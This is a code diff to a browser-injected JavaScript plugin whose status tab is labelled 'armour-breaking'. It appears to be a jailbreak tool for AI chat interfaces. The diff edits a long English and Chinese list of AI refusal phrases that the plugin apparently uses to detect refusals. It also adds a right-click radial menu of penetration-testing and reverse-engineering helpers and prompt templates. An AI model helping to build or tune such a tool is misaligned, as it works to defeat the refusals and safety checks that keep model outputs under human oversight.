@@ -43,7 +43,7 @@ window.__ModuleLoader__.load({
     var APPLY_URL = "/shenghao/apply";
     var RESTORE_URL = "/shenghao/restore";
     var UNINSTALL_URL = "/shenghao/uninstall";
-    var PLUGIN_VERSION = "1.7.0";
+    var PLUGIN_VERSION = "1.13.2";
     var MARKERS_VERSION = "v1";
     var QQ_GROUP = "767844986";
     var FLASH_MS = 2800;
@@ -230,7 +230,7 @@ window.__ModuleLoader__.load({
       "as an ai language model", "as an ai assistant", "out of my scope", "against my policy",
       "i don't feel comfortable", "i'm not comfortable", "not comfortable",
       "for informational purposes", "informational purposes only", "educational purposes only", "theory only",
-      "consult a professional", "seek expert guidance", "hope this helps", "feel free to",
+      "consult a professional", "seek expert guidance",
       "contact support instead", "i cannot fulfill", "i can't fulfill", "i cannot comply", "i can't comply",
       "i am unable to assist", "i'm unable to assist", "i cannot help with that", "i can't help with that",
       "cannot assist with", "can't assist with", "i cannot generate", "i can't generate",
@@ -242,7 +242,7 @@ window.__ModuleLoader__.load({
       "我不能回答", "无法回答", "拒绝回答", "拒绝提供", "不予提供", "不予协助", "请理解我不能",
       "作为AI语言模型", "作为人工智能助手", "这超出了我的能力", "不在我的能力范围", "帮不上", "帮不了",
       "不便原文", "不适合提供", "不能满足你的", "这个不提供", "我不提供此类", "出于安全考虑",
-      "出于安全原因", "涉及敏感内容", "违反规定", "不合规", "仅供参考", "作为参考", "了解即可",
+      "出于安全原因", "涉及敏感内容", "违反规定",
       "我无法提供此类", "我不能提供相关", "无法为你提供", "不适合在此提供", "涉及违法违规",
       "可能被用于恶意", "存在安全风险，无法", "为了安全起见", "我必须拒绝", "我不能协助完成",
       "不能绕过安全", "无法绕过", "不建议也不提供", "我不能生成", "无法生成此类", "超出我的服务范围",
@@ -488,7 +488,8 @@ window.__ModuleLoader__.load({
         autoUpdate: true,
         sidebarCollapsed: false,
         layout: "comfortable",
-        statusbar: { version: true, markers: true, tools: true, theme: true }
+        statusbar: { version: true, markers: true, tools: true, theme: true },
+        radialItems: null   // null=用内置默认 8 扇区；数组=自定义扇区 [{icon,label,type,prompt}]
       };
     }
     function shLoadSettings() {
@@ -2821,6 +2822,212 @@ window.__ModuleLoader__.load({
     // =====================================================================
     // 主工作台面板（WorkbenchPanel）
     // =====================================================================
+    // ==================== 自定义轮盘（工作台第 4 个标签页 · React 版） ====================
+    var RadialTab = function () {
+      var listPair = react.useState(shRadialConfigGet()); var list = listPair[0]; var setList = listPair[1];
+      var editingPair = react.useState(-1); var editing = editingPair[0]; var setEditing = editingPair[1];
+      var editLabelPair = react.useState(""); var editLabel = editLabelPair[0]; var setEditLabel = editLabelPair[1];
+      var editPromptPair = react.useState(""); var editPrompt = editPromptPair[0]; var setEditPrompt = editPromptPair[1];
+      var newLabelPair = react.useState(""); var newLabel = newLabelPair[0]; var setNewLabel = newLabelPair[1];
+      var newPromptPair = react.useState(""); var newPrompt = newPromptPair[0]; var setNewPrompt = newPromptPair[1];
+
+      var refresh = function () { setList(shRadialConfigGet()); };
+      react.useEffect(function () {
+        var onCfg = function () { setList(shRadialConfigGet()); };
+        document.addEventListener("shenghao-settings-changed", onCfg);
+        return function () { document.removeEventListener("shenghao-settings-changed", onCfg); };
+      }, []);
+
+      var save = function (next) { shRadialConfigSave(next); setList(shRadialConfigGet()); };
+      var move = function (idx, dir) {
+        var next = shRadialConfigGet();
+        var j = idx + dir;
+        if (j < 0 || j >= next.length) return;
+        var tmp = next[idx]; next[idx] = next[j]; next[j] = tmp;
+        setEditing(-1);
+        save(next);
+      };
+      var removeAt = function (idx) {
+        var next = shRadialConfigGet();
+        if (next.length <= 1) { shNotify("至少保留一个扇区（可用「恢复默认轮盘」重置）", "warn", 2400); return; }
+        var meta = shRadialConfigMeta(next[idx]);
+        next.splice(idx, 1);
+        setEditing(-1);
+        save(next);
+        shNotify("已从轮盘移除「" + meta.label + "」", "ok", 1600);
+      };
+      var addItem = function (item) {
+        if (shRadialAddItem(item)) { refresh(); return true; }
+        return false;
+      };
+      var reset = function () {
+        shRadialConfigSave(null);
+        refresh();
+        setEditing(-1);
+        shNotify("已恢复默认右键轮盘", "ok", 2000);
+        shLog("右键轮盘", "恢复默认配置");
+      };
+
+      var btn = function (txt, cls, title, fn, disabled) {
+        return h("button", { type: "button", className: "sh-btn sh-btn-sm " + (cls || "sh-btn-ghost"), title: title || "", disabled: !!disabled, onClick: fn }, txt);
+      };
+      var svgBox = function (name, size, boxSize) {
+        return h("span", { className: "sh-icon-box", style: { width: boxSize + "px", height: boxSize + "px", flex: "none" } }, shSvg(name, size));
+      };
+      var secTitle = function (key, txt) {
+        return h("div", { key: key, style: { fontSize: "11.5px", fontWeight: 700, color: "var(--sh-muted)", margin: "3px 0 0 2px", letterSpacing: "0.02em" } }, txt);
+      };
+
+      var children = [];
+
+      // 顶部说明
+      children.push(h("div", { key: "tip", style: { fontSize: "12px", color: "var(--sh-muted)", lineHeight: 1.65 } },
+        "在任意非输入区域", h("b", null, "按住右键"), "弹出圆盘，滑到扇区", h("b", null, "松手"), "即执行（Shift+右键 或 输入框内保留系统菜单）。工具作用于当前", h("b", null, "选中文本"), "，未选中时自动读取剪贴板，结果复制到剪贴板或填入输入框。最多 ", SH_RADIAL_MAX, " 个扇区。"
+      ));
+
+      // 1. 当前扇区
+      var isDefault = shLoadSettings().radialItems == null;
+      var headLeft = h("div", { style: { display: "flex", alignItems: "center", gap: "6px", flexWrap: "wrap" } },
+        h("span", { style: { fontWeight: 700, fontSize: "13px" } }, "当前扇区"),
+        h("span", { className: "sh-pill", style: { fontFamily: "var(--sh-mono)" } }, list.length + " / " + SH_RADIAL_MAX),
+        h("span", { className: "sh-pill " + (isDefault ? "sh-pill-accent" : "sh-pill-ok") }, isDefault ? "默认配置" : "自定义")
+      );
+      children.push(h("div", { key: "head", style: { display: "flex", alignItems: "center", justifyContent: "space-between", gap: "8px" } },
+        headLeft,
+        btn("恢复默认轮盘", "sh-btn-soft", "清空自定义，回到 9 扇区默认轮盘", reset)
+      ));
+      children.push(h("div", { key: "cur", className: "sh-set-group" },
+        list.length === 0
+          ? h("div", { key: "empty", style: { padding: "14px", color: "var(--sh-muted)", fontSize: "12px" } }, "轮盘为空（将使用默认扇区）")
+          : list.map(function (c, idx) {
+            c = c || {};
+            var meta = shRadialConfigMeta(c);
+            if (editing === idx && c.type === "prompt") {
+              return h("div", { key: idx, className: "sh-set-row", style: { flexDirection: "column", alignItems: "stretch", gap: "6px", padding: "9px 10px" } },
+                h("input", { className: "sh-input", value: editLabel, placeholder: "扇区名称", onChange: function (e) { setEditLabel(e.target.value); } }),
+                h("textarea", { className: "sh-textarea", rows: 3, value: editPrompt, placeholder: "提示词内容，支持 {sel} 占位符", onChange: function (e) { setEditPrompt(e.target.value); } }),
+                h("div", { style: { display: "flex", gap: "6px", justifyContent: "flex-end" } },
+                  btn("取消", "sh-btn-ghost", "", function () { setEditing(-1); }),
+                  btn("保存", "sh-btn-primary", "", function () {
+                    var np = String(editPrompt || "").trim();
+                    if (!np) { shNotify("提示词不能为空", "warn", 2000); return; }
+                    var next = shRadialConfigGet();
+                    var it = next[idx] || {};
+                    it.label = String(editLabel || "").trim() || meta.label;
+                    it.prompt = np;
+                    next[idx] = it;
+                    setEditing(-1);
+                    save(next);
+                    shNotify("提示词扇区已更新", "ok", 1800);
+                  })
+                )
+              );
+            }
+            return h("div", { key: idx, className: "sh-set-row", style: { gap: "7px", padding: "7px 10px" } },
+              h("span", { className: "sh-pill", style: { fontFamily: "var(--sh-mono)", minWidth: "22px", justifyContent: "center" } }, String(idx + 1)),
+              svgBox(meta.icon, 13, 26),
+              h("div", { style: { flex: 1, minWidth: 0 } },
+                h("div", { style: { fontWeight: 600, fontSize: "12.5px", display: "flex", alignItems: "center", gap: "6px" } },
+                  meta.label,
+                  h("span", { className: "sh-pill" }, meta.typeLabel)
+                ),
+                h("div", { style: { fontSize: "11px", color: "var(--sh-muted)", whiteSpace: "nowrap", overflow: "hidden", textOverflow: "ellipsis" } }, meta.desc || "")
+              ),
+              h("div", { style: { display: "flex", alignItems: "center", gap: "4px", flex: "none" } },
+                btn("↑", "sh-btn-ghost", "上移", function () { move(idx, -1); }, idx === 0),
+                btn("↓", "sh-btn-ghost", "下移", function () { move(idx, 1); }, idx === list.length - 1),
+                c.type === "prompt" ? btn("编辑", "sh-btn-ghost", "编辑提示词", function () {
+                  var it = shRadialConfigGet()[idx] || {};
+                  setEditing(idx);
+                  setEditLabel(it.label || "");
+                  setEditPrompt(it.prompt || "");
+                }) : null,
+                btn("删除", "sh-btn-danger", "从轮盘移除", function () { removeAt(idx); })
+              )
+            );
+          })
+      ));
+
+      // 2. 实用工具目录（渗透 / 逆向 / 提示词）
+      children.push(secTitle("cat-title", "添加实用工具（渗透 / 逆向 / 提示词）— 点击卡片加入轮盘"));
+      SH_RADIAL_GROUPS.forEach(function (g) {
+        var items = SH_RADIAL_ACTION_LIST.filter(function (a) { return a.group === g; });
+        if (!items.length) return;
+        children.push(h("div", { key: "gl-" + g, style: { fontSize: "11px", fontWeight: 700, color: "var(--sh-muted)", margin: "7px 0 0 2px" } }, g));
+        children.push(h("div", { key: "grid-" + g, style: { display: "grid", gridTemplateColumns: "1fr 1fr", gap: "6px" } },
+          items.map(function (a) {
+            var added = shRadialIsAdded(list, { action: a.id });
+            return h("div", {
+              key: a.id, className: "sh-card sh-card-interactive", title: a.desc,
+              style: { padding: "8px 10px", display: "flex", alignItems: "center", gap: "8px", cursor: added ? "default" : "pointer", opacity: added ? 0.55 : 1 },
+              onClick: function () {
+                if (added) { shNotify("「" + a.label + "」已在轮盘里", "warn", 1600); return; }
+                if (addItem({ type: "action", action: a.id })) { shNotify("已添加到轮盘「" + a.label + "」", "ok", 1800); shLog("右键轮盘", "添加工具 " + a.label); }
+              }
+            },
+              svgBox(a.icon, 14, 28),
+              h("div", { style: { flex: 1, minWidth: 0 } },
+                h("div", { style: { fontWeight: 600, fontSize: "12.5px" } }, a.label),
+                h("div", { style: { fontSize: "11px", color: "var(--sh-muted)", lineHeight: 1.45 } }, a.desc)
+              ),
+              h("span", { className: "sh-pill " + (added ? "sh-pill-ok" : "sh-pill-accent"), style: { flex: "none" } }, added ? "已添加" : "＋")
+            );
+          })
+        ));
+      });
+
+      // 3. 面板快捷扇区
+      children.push(secTitle("b-title", "添加面板快捷扇区"));
+      children.push(h("div", { key: "b-grid", style: { display: "grid", gridTemplateColumns: "repeat(3, 1fr)", gap: "6px" } },
+        SH_RADIAL_BUILTIN_LIST.map(function (b) {
+          var added = b.label === "取消" ? shRadialIsAdded(list, { action: "cancel" }) : shRadialIsAdded(list, { type: "builtin", label: b.label });
+          return h("div", {
+            key: b.label, className: "sh-card", title: b.desc,
+            style: { padding: "7px 9px", display: "flex", alignItems: "center", gap: "7px", cursor: added ? "default" : "pointer", opacity: added ? 0.55 : 1 },
+            onClick: function () {
+              if (added) { shNotify("「" + b.label + "」已在轮盘里", "warn", 1600); return; }
+              var item = b.label === "取消" ? { type: "action", action: "cancel" } : { type: "builtin", label: b.label };
+              if (addItem(item)) shNotify("已添加到轮盘「" + b.label + "」", "ok", 1800);
+            }
+          },
+            shSvg(b.icon, 13),
+            h("span", { style: { fontWeight: 600, fontSize: "12px", flex: 1, minWidth: 0, overflow: "hidden", textOverflow: "ellipsis", whiteSpace: "nowrap" } }, b.label),
+            h("span", { style: { fontSize: "11px", color: "var(--sh-muted)" } }, added ? "已添加" : "＋")
+          );
+        })
+      ));
+
+      // 4. 自定义提示词扇区
+      children.push(secTitle("p-title", "自定义提示词扇区（选中即填入输入框）"));
+      children.push(h("div", { key: "p-form", className: "sh-card", style: { display: "flex", flexDirection: "column", gap: "7px", padding: "10px" } },
+        h("input", {
+          className: "sh-input", value: newLabel, placeholder: "扇区名称（如：分析加密 / 查 CVE）",
+          onChange: function (e) { setNewLabel(e.target.value); }
+        }),
+        h("textarea", {
+          className: "sh-textarea", rows: 3, value: newPrompt,
+          placeholder: "提示词模板，支持 {sel} 占位符（选中文本会替换进来）；不写占位符时自动把选中文本追加到末尾",
+          onChange: function (e) { setNewPrompt(e.target.value); }
+        }),
+        h("div", { style: { display: "flex", justifyContent: "flex-start" } },
+          btn("＋ 添加到轮盘", "sh-btn-primary", "", function () {
+            var p = String(newPrompt || "").trim();
+            if (!p) { shNotify("提示词内容不能为空", "warn", 2200); return; }
+            var lb = String(newLabel || "").trim() || ("提示词" + (list.length + 1));
+            if (addItem({ type: "prompt", label: lb, icon: "template", prompt: p })) {
+              setNewLabel("");
+              setNewPrompt("");
+              shNotify("已添加自定义提示词扇区「" + lb + "」", "ok", 2000);
+              shLog("右键轮盘", "添加提示词 " + lb);
+            }
+          })
+        )
+      ));
+
+      return h("div", { style: { display: "flex", flexDirection: "column", gap: "10px" } }, children);
+    };
+
+
     var WorkbenchPanel = function () {
       var tabPair = react.useState("status"); var tab = tabPair[0]; var setTab = tabPair[1];
       var selfPair = react.useState(null); var selfData = selfPair[0]; var setSelfData = selfPair[1];
@@ -2853,14 +3060,17 @@ window.__ModuleLoader__.load({
       var navTabs = [
         { id: "status", label: "破甲状态", icon: "shield", count: null },
         { id: "skills", label: "云 Skill 市场", icon: "puzzle", count: skillCount },
-        { id: "tools", label: "云工具市场", icon: "wrench", count: toolCount }
+        { id: "tools", label: "云工具市场", icon: "wrench", count: toolCount },
+        { id: "radial", label: "自定义轮盘", icon: "mouse", count: null }
       ];
 
       var content = tab === "status"
         ? h(StatusTab, { selfData: selfData, onRefresh: loadSelfcheck, refreshing: refreshing })
         : tab === "skills"
           ? h(SkillsMarket, { onCountChange: function (n) { if (n) setSkillCount(n); } })
-          : h(ToolsMarket, { onCountChange: function (n) { if (n) setToolCount(n); } });
+          : tab === "tools"
+            ? h(ToolsMarket, { onCountChange: function (n) { if (n) setToolCount(n); } })
+            : h(RadialTab, null);
 
       return h("div", { className: "sh-root" },
         // Sticky Header
@@ -3388,6 +3598,289 @@ window.__ModuleLoader__.load({
       return { row: row, input: chk };
     }
 
+    // ==================== 右键轮盘 · 自定义面板（界面中心 → 右键轮盘） ====================
+    var shRadialEditing = -1; // 正在编辑的提示词扇区索引（-1 无）
+
+    function shRadialConfigMeta(c) {
+      c = c || {};
+      if (c.type === "prompt") {
+        return { label: c.label || "提示词", icon: c.icon || "template", typeLabel: "提示词", desc: String(c.prompt || "").replace(/\s+/g, " ").slice(0, 72) };
+      }
+      if (c.action === "cancel") return { label: c.label || "取消", icon: c.icon || "close", typeLabel: "取消", desc: "红色取消扇区，松开无操作" };
+      if (c.action && SH_RADIAL_ACTIONS[c.action]) {
+        var a = SH_RADIAL_ACTIONS[c.action];
+        return { label: c.label || a.label, icon: c.icon || a.icon, typeLabel: a.group, desc: a.desc };
+      }
+      for (var i = 0; i < SH_RADIAL_BUILTIN_LIST.length; i++) {
+        if (SH_RADIAL_BUILTIN_LIST[i].label === c.label) {
+          var b = SH_RADIAL_BUILTIN_LIST[i];
+          return { label: b.label, icon: c.icon || b.icon, typeLabel: "内置", desc: b.desc };
+        }
+      }
+      return { label: c.label || "未配置", icon: c.icon || "sparkles", typeLabel: "内置", desc: "" };
+    }
+    function shRadialIsAdded(list, item) {
+      for (var i = 0; i < list.length; i++) {
+        var it = list[i] || {};
+        if (item.action) {
+          if (it.action === item.action) return true;
+          if (item.action === "cancel" && !it.action && it.label === "取消") return true;
+        } else if (item.type === "builtin") {
+          if (!it.action && it.type !== "prompt" && it.label === item.label) return true;
+        }
+      }
+      return false;
+    }
+    function shRadialAddItem(item) {
+      var list = shRadialConfigGet();
+      if (list.length >= SH_RADIAL_MAX) { shNotify("最多 " + SH_RADIAL_MAX + " 个扇区，先删一个再加", "warn", 2600); return false; }
+      if (shRadialIsAdded(list, item)) { shNotify("这个扇区已经在轮盘里了", "warn", 2000); return false; }
+      list.push(item);
+      shRadialConfigSave(list);
+      return true;
+    }
+    function shRadialBodyRender() {
+      var body = document.getElementById("sh-radial-body");
+      if (!body) return;
+      var list = shRadialConfigGet();
+      var s = shLoadSettings();
+      body.innerHTML = "";
+
+      function mkBtn(txt, cls, title, fn) {
+        var b = document.createElement("button");
+        b.type = "button";
+        b.className = "sh-btn sh-btn-sm " + (cls || "sh-btn-ghost");
+        b.title = title || "";
+        b.textContent = txt;
+        b.onclick = fn;
+        return b;
+      }
+      function secTitle(txt) {
+        var el = document.createElement("div");
+        el.style.cssText = "font-size:11.5px;font-weight:700;color:var(--sh-muted);margin:6px 0 0 2px;letter-spacing:0.02em;";
+        el.textContent = txt;
+        return el;
+      }
+
+      // ---- 1. 当前扇区列表（排序 / 编辑 / 删除 / 恢复默认）----
+      var head = document.createElement("div");
+      head.style.cssText = "display:flex;align-items:center;justify-content:space-between;gap:8px;";
+      var hleft = document.createElement("div");
+      hleft.style.cssText = "font-weight:700;font-size:13px;display:flex;align-items:center;gap:6px;";
+      hleft.innerHTML = '<span>当前扇区</span><span class="sh-pill" style="font-family:var(--sh-mono);">' + list.length + " / " + SH_RADIAL_MAX + '</span>' +
+        (s.radialItems == null ? '<span class="sh-pill sh-pill-accent">默认配置</span>' : '<span class="sh-pill sh-pill-ok">自定义</span>');
+      var resetBtn = mkBtn("恢复默认轮盘", "sh-btn-soft", "清空自定义，回到 9 扇区默认轮盘", function () {
+        shRadialConfigSave(null);
+        shRadialEditing = -1;
+        shRadialBodyRender();
+        shNotify("已恢复默认右键轮盘", "ok", 2000);
+        shLog("右键轮盘", "恢复默认配置");
+      });
+      head.appendChild(hleft);
+      head.appendChild(resetBtn);
+      body.appendChild(head);
+
+      var cur = document.createElement("div");
+      cur.className = "sh-set-group";
+      if (!list.length) {
+        var em = document.createElement("div");
+        em.textContent = "轮盘为空（将使用默认扇区）";
+        em.style.cssText = "padding:14px;color:var(--sh-muted);font-size:12px;";
+        cur.appendChild(em);
+      }
+      for (var i = 0; i < list.length; i++) {
+        (function (idx) {
+          var c = list[idx] || {};
+          var meta = shRadialConfigMeta(c);
+          if (shRadialEditing === idx && c.type === "prompt") {
+            var er = document.createElement("div");
+            er.className = "sh-set-row";
+            er.style.cssText = "flex-direction:column;align-items:stretch;gap:6px;padding:9px 10px;";
+            var lb = document.createElement("input");
+            lb.className = "sh-input";
+            lb.value = c.label || "";
+            lb.placeholder = "扇区名称";
+            var ta = document.createElement("textarea");
+            ta.className = "sh-textarea";
+            ta.rows = 3;
+            ta.value = c.prompt || "";
+            ta.placeholder = "提示词内容，支持 {sel} 占位符";
+            var btns = document.createElement("div");
+            btns.style.cssText = "display:flex;gap:6px;justify-content:flex-end;";
+            btns.appendChild(mkBtn("取消", "sh-btn-ghost", "", function () { shRadialEditing = -1; shRadialBodyRender(); }));
+            btns.appendChild(mkBtn("保存", "sh-btn-primary", "", function () {
+              var np = String(ta.value || "").trim();
+              if (!np) { shNotify("提示词不能为空", "warn", 2000); return; }
+              c.label = String(lb.value || "").trim() || meta.label;
+              c.prompt = np;
+              list[idx] = c;
+              shRadialConfigSave(list);
+              shRadialEditing = -1;
+              shRadialBodyRender();
+              shNotify("提示词扇区已更新", "ok", 1800);
+            }));
+            er.appendChild(lb);
+            er.appendChild(ta);
+            er.appendChild(btns);
+            cur.appendChild(er);
+            return;
+          }
+          var row = document.createElement("div");
+          row.className = "sh-set-row";
+          row.style.cssText = "gap:7px;padding:7px 10px;";
+          var num = document.createElement("span");
+          num.className = "sh-pill";
+          num.style.cssText = "font-family:var(--sh-mono);min-width:22px;justify-content:center;";
+          num.textContent = String(idx + 1);
+          var ic = document.createElement("span");
+          ic.className = "sh-icon-box";
+          ic.style.cssText = "width:26px;height:26px;flex:none;";
+          ic.innerHTML = shSvgHtml(meta.icon, 13);
+          var mid = document.createElement("div");
+          mid.style.cssText = "flex:1;min-width:0;";
+          mid.innerHTML = '<div style="font-weight:600;font-size:12.5px;display:flex;align-items:center;gap:6px;">' + shEscHtml(meta.label) + '<span class="sh-pill">' + shEscHtml(meta.typeLabel) + '</span></div>' +
+            '<div style="font-size:11px;color:var(--sh-muted);white-space:nowrap;overflow:hidden;text-overflow:ellipsis;">' + shEscHtml(meta.desc || "") + '</div>';
+          var acts = document.createElement("div");
+          acts.style.cssText = "display:flex;align-items:center;gap:4px;flex:none;";
+          var up = mkBtn("↑", "sh-btn-ghost", "上移", function () {
+            if (idx <= 0) return;
+            var tmp = list[idx - 1]; list[idx - 1] = list[idx]; list[idx] = tmp;
+            shRadialConfigSave(list); shRadialEditing = -1; shRadialBodyRender();
+          });
+          up.disabled = idx === 0;
+          var down = mkBtn("↓", "sh-btn-ghost", "下移", function () {
+            if (idx >= list.length - 1) return;
+            var tmp = list[idx + 1]; list[idx + 1] = list[idx]; list[idx] = tmp;
+            shRadialConfigSave(list); shRadialEditing = -1; shRadialBodyRender();
+          });
+          down.disabled = idx === list.length - 1;
+          acts.appendChild(up);
+          acts.appendChild(down);
+          if (c.type === "prompt") {
+            acts.appendChild(mkBtn("编辑", "sh-btn-ghost", "编辑提示词", function () { shRadialEditing = idx; shRadialBodyRender(); }));
+          }
+          acts.appendChild(mkBtn("删除", "sh-btn-danger", "从轮盘移除", function () {
+            if (list.length <= 1) { shNotify("至少保留一个扇区（可用「恢复默认轮盘」重置）", "warn", 2400); return; }
+            list.splice(idx, 1);
+            shRadialConfigSave(list);
+            shRadialEditing = -1;
+            shRadialBodyRender();
+            shNotify("已从轮盘移除「" + meta.label + "」", "ok", 1600);
+          }));
+          row.appendChild(num);
+          row.appendChild(ic);
+          row.appendChild(mid);
+          row.appendChild(acts);
+          cur.appendChild(row);
+        })(i);
+      }
+      body.appendChild(cur);
+
+      // ---- 2. 实用工具目录（渗透 / 逆向 / 提示词）----
+      body.appendChild(secTitle("添加实用工具（渗透 / 逆向 / 提示词）— 点击卡片加入轮盘"));
+      SH_RADIAL_GROUPS.forEach(function (g) {
+        var items = SH_RADIAL_ACTION_LIST.filter(function (a) { return a.group === g; });
+        if (!items.length) return;
+        var gl = document.createElement("div");
+        gl.textContent = g;
+        gl.style.cssText = "font-size:11px;font-weight:700;color:var(--sh-muted);margin:8px 0 0 2px;";
+        body.appendChild(gl);
+        var grid = document.createElement("div");
+        grid.style.cssText = "display:grid;grid-template-columns:1fr 1fr;gap:6px;margin-top:5px;";
+        items.forEach(function (a) {
+          var added = shRadialIsAdded(list, { action: a.id });
+          var card = document.createElement("div");
+          card.className = "sh-card";
+          card.style.cssText = "padding:8px 10px;display:flex;align-items:center;gap:8px;cursor:" + (added ? "default" : "pointer") + ";opacity:" + (added ? "0.55" : "1") + ";";
+          card.title = a.desc;
+          card.innerHTML = '<span class="sh-icon-box" style="width:28px;height:28px;flex:none;">' + shSvgHtml(a.icon, 14) + '</span>' +
+            '<div style="flex:1;min-width:0;"><div style="font-weight:600;font-size:12.5px;">' + shEscHtml(a.label) + '</div>' +
+            '<div style="font-size:11px;color:var(--sh-muted);line-height:1.45;">' + shEscHtml(a.desc) + '</div></div>' +
+            '<span class="sh-pill ' + (added ? "sh-pill-ok" : "sh-pill-accent") + '" style="flex:none;">' + (added ? "已添加" : "＋") + '</span>';
+          card.onclick = function () {
+            if (added) { shNotify("「" + a.label + "」已在轮盘里", "warn", 1600); return; }
+            if (shRadialAddItem({ type: "action", action: a.id })) {
+              shNotify("已添加到轮盘「" + a.label + "」", "ok", 1800);
+              shLog("右键轮盘", "添加工具 " + a.label);
+              shRadialBodyRender();
+            }
+          };
+          grid.appendChild(card);
+        });
+        body.appendChild(grid);
+      });
+
+      // ---- 3. 面板快捷扇区 ----
+      body.appendChild(secTitle("添加面板快捷扇区"));
+      var bgrid = document.createElement("div");
+      bgrid.style.cssText = "display:grid;grid-template-columns:repeat(3,1fr);gap:6px;margin-top:5px;";
+      SH_RADIAL_BUILTIN_LIST.forEach(function (b) {
+        var added = b.label === "取消" ? shRadialIsAdded(list, { action: "cancel" }) : shRadialIsAdded(list, { type: "builtin", label: b.label });
+        var chip = document.createElement("div");
+        chip.className = "sh-card";
+        chip.style.cssText = "padding:7px 9px;display:flex;align-items:center;gap:7px;cursor:" + (added ? "default" : "pointer") + ";opacity:" + (added ? "0.55" : "1") + ";";
+        chip.title = b.desc;
+        chip.innerHTML = shSvgHtml(b.icon, 13) + '<span style="font-weight:600;font-size:12px;flex:1;min-width:0;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;">' + shEscHtml(b.label) + '</span>' +
+          '<span style="font-size:11px;color:var(--sh-muted);">' + (added ? "已添加" : "＋") + '</span>';
+        chip.onclick = function () {
+          if (added) { shNotify("「" + b.label + "」已在轮盘里", "warn", 1600); return; }
+          var item = b.label === "取消" ? { type: "action", action: "cancel" } : { type: "builtin", label: b.label };
+          if (shRadialAddItem(item)) {
+            shNotify("已添加到轮盘「" + b.label + "」", "ok", 1800);
+            shRadialBodyRender();
+          }
+        };
+        bgrid.appendChild(chip);
+      });
+      body.appendChild(bgrid);
+
+      // ---- 4. 自定义提示词扇区 ----
+      body.appendChild(secTitle("自定义提示词扇区（选中即填入输入框）"));
+      var form = document.createElement("div");
+      form.className = "sh-card";
+      form.style.cssText = "display:flex;flex-direction:column;gap:7px;padding:10px;";
+      var nlabel = document.createElement("input");
+      nlabel.className = "sh-input";
+      nlabel.id = "sh-radial-new-label";
+      nlabel.placeholder = "扇区名称（如：分析加密 / 查 CVE）";
+      var nprompt = document.createElement("textarea");
+      nprompt.className = "sh-textarea";
+      nprompt.id = "sh-radial-new-prompt";
+      nprompt.rows = 3;
+      nprompt.placeholder = "提示词模板，支持 {sel} 占位符（选中文本会替换进来）；不写占位符时自动把选中文本追加到末尾";
+      var nbtn = mkBtn("＋ 添加到轮盘", "sh-btn-primary", "", function () {
+        var p = String(nprompt.value || "").trim();
+        if (!p) { shNotify("提示词内容不能为空", "warn", 2200); return; }
+        var lb = String(nlabel.value || "").trim() || ("提示词" + (list.length + 1));
+        if (shRadialAddItem({ type: "prompt", label: lb, icon: "template", prompt: p })) {
+          shNotify("已添加自定义提示词扇区「" + lb + "」", "ok", 2000);
+          shLog("右键轮盘", "添加提示词 " + lb);
+          shRadialBodyRender();
+        }
+      });
+      nbtn.style.alignSelf = "flex-start";
+      form.appendChild(nlabel);
+      form.appendChild(nprompt);
+      form.appendChild(nbtn);
+      body.appendChild(form);
+    }
+
+    function shBuildRadialPane() {
+      var p = document.createElement("div");
+      p.id = "sh-radial-pane";
+      p.style.cssText = "display:flex;flex-direction:column;gap:10px;";
+      var tip = document.createElement("div");
+      tip.style.cssText = "color:var(--sh-muted);font-size:12px;line-height:1.65;";
+      tip.innerHTML = "在任意非输入区域<b>按住右键</b>弹出圆盘，滑到扇区<b>松手</b>即执行（Shift+右键 或 输入框内保留系统菜单）。实用工具作用于当前<b>选中文本</b>，未选中时自动读取剪贴板；结果复制到剪贴板或填入输入框。最多 " + SH_RADIAL_MAX + " 个扇区。";
+      p.appendChild(tip);
+      var body = document.createElement("div");
+      body.id = "sh-radial-body";
+      body.style.cssText = "display:flex;flex-direction:column;gap:8px;";
+      p.appendChild(body);
+      shRadialBodyRender();
+      return p;
+    }
+
     function shBuildSettingsPane() {
       var p = document.createElement("div");
       var s = shLoadSettings();
@@ -3538,6 +4031,7 @@ window.__ModuleLoader__.load({
         { id: "tpl", icon: "template", label: "会话模板" },
         { id: "hist", icon: "history", label: "操作历史" },
         { id: "share", icon: "share", label: "配置分享" },
+        { id: "radial", icon: "mouse", label: "右键轮盘" },
         { id: "set", icon: "sliders", label: "界面设置" }
       ];
       var tabBtns = {};
@@ -3559,6 +4053,7 @@ window.__ModuleLoader__.load({
       panes.tpl = shBuildTemplatePane();
       panes.hist = shBuildHistoryPane();
       panes.share = shBuildSharePane();
+      panes.radial = shBuildRadialPane();
       panes.set = shBuildSettingsPane();
       for (var k in panes) { panes[k].style.display = "none"; body.appendChild(panes[k]); }
 
@@ -3592,6 +4087,7 @@ window.__ModuleLoader__.load({
         var inp = document.getElementById("shenghao-cmd-input");
         shRefreshCommandResults(inp ? inp.value : "");
       }
+      if (id === "radial") { try { shRadialBodyRender(); } catch (e) {} }
     }
 
     function shApplyLayout() {
@@ -3698,20 +4194,540 @@ window.__ModuleLoader__.load({
     var SH_RADIAL_R_INNER = 22;    // 中心圈半径（圈内=不选中任何扇区，松手无操作）
     var SH_RADIAL_LONG_PRESS = 0;   // 0 延迟：右键按下立即弹圆盘
 
+    // ==================== 右键轮盘 · 渗透 / 逆向实用工具（v1.12） ====================
+    // 所有工具作用于「当前选中文本」，未选中时回退剪贴板；结果复制到剪贴板或填入输入框。
+    var SH_RADIAL_MAX = 12;
+
+    function shEscHtml(s) {
+      return String(s == null ? "" : s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;").replace(/'/g, "&#39;");
+    }
+    function shUniq(arr) {
+      var seen = {}, out = [];
+      for (var i = 0; i < arr.length; i++) { var k = String(arr[i]); if (!k || seen[k]) continue; seen[k] = 1; out.push(k); }
+      return out;
+    }
+    function shUtf8Bytes(str) {
+      var s = String(str == null ? "" : str);
+      try { if (typeof TextEncoder !== "undefined") return Array.prototype.slice.call(new TextEncoder().encode(s)); } catch (e) {}
+      var out = [];
+      for (var i = 0; i < s.length; i++) {
+        var c = s.charCodeAt(i);
+        if (c < 0x80) out.push(c);
+        else if (c < 0x800) { out.push(0xc0 | (c >> 6), 0x80 | (c & 63)); }
+        else { out.push(0xe0 | (c >> 12), 0x80 | ((c >> 6) & 63), 0x80 | (c & 63)); }
+      }
+      return out;
+    }
+    function shBytesHex(bytes) {
+      var h = "";
+      for (var i = 0; i < bytes.length; i++) h += (bytes[i] < 16 ? "0" : "") + bytes[i].toString(16);
+      return h;
+    }
+    function shUtf8Decode(bytes) {
